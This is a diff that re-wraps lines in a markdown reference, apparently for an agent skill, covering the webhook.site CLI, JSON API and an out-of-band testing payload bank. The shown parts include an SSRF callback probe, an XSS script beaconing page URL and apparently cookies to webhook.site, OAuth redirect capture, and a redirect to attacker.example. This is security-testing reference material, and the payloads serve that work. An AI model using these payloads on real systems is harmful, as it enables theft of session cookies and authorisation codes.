@@ -1,6 +1,8 @@
 # webhook.site Usage Matrix
 
-Reference companion to `SKILL.md`. Load when you need the full `whcli` flag surface, JSON API map, OAST payload bank, Custom Action recipes, or a side-by-side comparison with related OAST/tunneling tools.
+Reference companion to `SKILL.md`. Load when you need the full `whcli` flag
+surface, JSON API map, OAST payload bank, Custom Action recipes, or a
+side-by-side comparison with related OAST/tunneling tools.
 
 ## Table of Contents
 
@@ -17,7 +19,8 @@ Reference companion to `SKILL.md`. Load when you need the full `whcli` flag surf
 
 ### `whcli forward`
 
-Streams every request captured by a token to a local target (or just to stdout). Long-polls / websockets against `https://webhook.site`.
+Streams every request captured by a token to a local target (or just to stdout).
+Long-polls / websockets against `https://webhook.site`.
 
 | Flag | Env equivalent | Default | Purpose |
 | --- | --- | --- | --- |
@@ -30,7 +33,8 @@ Streams every request captured by a token to a local target (or just to stdout).
 
 ### `whcli exec`
 
-Runs a local command per captured request. The raw request body is piped to the command's stdin; selected metadata is exposed via environment variables.
+Runs a local command per captured request. The raw request body is piped to the
+command's stdin; selected metadata is exposed via environment variables.
 
 | Flag | Env equivalent | Default | Purpose |
 | --- | --- | --- | --- |
@@ -38,7 +42,9 @@ Runs a local command per captured request. The raw request body is piped to the 
 | `--command=<CMD>` | `WH_COMMAND` | required | Shell command to spawn per request. |
 | `--api-key=<KEY>` | `WH_API_KEY` | optional | Same role as for `forward`. |
 
-Env vars injected into each spawned command include: `WH_REQUEST_ID`, `WH_METHOD`, `WH_URL`, `WH_IP`, `WH_USER_AGENT`, `WH_CONTENT_TYPE`, plus any `WH_HEADER_<NAME>` for received headers.
+Env vars injected into each spawned command include: `WH_REQUEST_ID`,
+`WH_METHOD`, `WH_URL`, `WH_IP`, `WH_USER_AGENT`, `WH_CONTENT_TYPE`, plus any
+`WH_HEADER_<NAME>` for received headers.
 
 ### Global
 
@@ -62,11 +68,14 @@ WH_LOG_LEVEL=info        # debug|info|warn|error
 NODE_TLS_REJECT_UNAUTHORIZED=1
 ```
 
-Prefer env vars over flags in shared shells so the API key never lands in `ps`/`history`.
+Prefer env vars over flags in shared shells so the API key never lands in
+`ps`/`history`.
 
 ## 3. JSON API Endpoint Reference
 
-Base URL: `https://webhook.site`. Header: `Api-Key: <KEY>` (required for write/private actions; many read endpoints accept anonymous calls subject to rate limits).
+Base URL: `https://webhook.site`. Header: `Api-Key: <KEY>` (required for
+write/private actions; many read endpoints accept anonymous calls subject to
+rate limits).
 
 | Method | Path | Purpose |
 | --- | --- | --- |
@@ -88,8 +97,11 @@ Base URL: `https://webhook.site`. Header: `Api-Key: <KEY>` (required for write/p
 
 Notes:
 
-- The body of every captured request is also a permanent URL: `https://webhook.site/<UUID>/<REQ_UUID>` (the same path the target hit), useful when chaining captures into pipelines.
-- DNSHook captures are exposed in the same `/requests` list as records with type=`dns`.
+- The body of every captured request is also a permanent URL:
+  `https://webhook.site/<UUID>/<REQ_UUID>` (the same path the target hit),
+  useful when chaining captures into pipelines.
+- DNSHook captures are exposed in the same `/requests` list as records with
+  type=`dns`.
 
 ## 4. OAST Payload Bank
 
@@ -101,7 +113,8 @@ GET /api/preview?u=http://<UUID>.webhook.site/ssrf
 POST /api/import {"source":"https://webhook.site/<UUID>/csv?from=<MARKER>"}
 ```
 
-Include host/param/timestamp markers in the path/query to attribute callbacks at scale.
+Include host/param/timestamp markers in the path/query to attribute callbacks at
+scale.
 
 ### 4.2 Blind XXE (HTTP egress)
 
@@ -154,7 +167,8 @@ fetch('https://webhook.site/<UUID>/x?l='+encodeURIComponent(location.href)+'&c='
 </script>
 ```
 
-For DOM/screenshot evidence prefer XSS Hunter; webhook.site captures the fetch beacon and headers cleanly enough for confirmation.
+For DOM/screenshot evidence prefer XSS Hunter; webhook.site captures the fetch
+beacon and headers cleanly enough for confirmation.
 
 ### 4.6 SSTI sanity (Jinja2 example — lab only)
 
@@ -164,8 +178,10 @@ For DOM/screenshot evidence prefer XSS Hunter; webhook.site captures the fetch b
 
 ### 4.7 OAuth / SAML redirect inspection
 
-- Set `redirect_uri=https://webhook.site/<UUID>` and walk the flow; the access code / id_token lands in the query of the captured request.
-- For SAML, set `RelayState` or ACS URL to the token URL to capture the SAMLResponse body.
+- Set `redirect_uri=https://webhook.site/<UUID>` and walk the flow; the access
+  code / id_token lands in the query of the captured request.
+- For SAML, set `RelayState` or ACS URL to the token URL to capture the
+  SAMLResponse body.
 
 ### 4.8 DNS exfil chunking
 
@@ -182,7 +198,8 @@ For DOM/screenshot evidence prefer XSS Hunter; webhook.site captures the fetch b
 ### 5.1 Always return 302 to attacker-controlled URL (OAuth abuse PoC)
 
 - Trigger: any request.
-- Action: `Set response` → status 302, header `Location: https://attacker.example/cb?code=<MARKER>`.
+- Action: `Set response` → status 302, header `Location:
+  https://attacker.example/cb?code=<MARKER>`.
 
 ### 5.2 Forward only authenticated callbacks to internal collector
 
@@ -220,4 +237,5 @@ Decision shortcut:
 - Need fast HTTP + DNS callback with a UI → **webhook.site**.
 - Need DNS / SMTP / LDAP / multi-protocol OAST → **interactsh**.
 - Need DOM/screenshot evidence for XSS → **XSS Hunter**.
-- Need to expose a real local app, not collect callbacks → **pinggy / ngrok / bore** depending on layer.
+- Need to expose a real local app, not collect callbacks → **pinggy / ngrok /
+  bore** depending on layer.
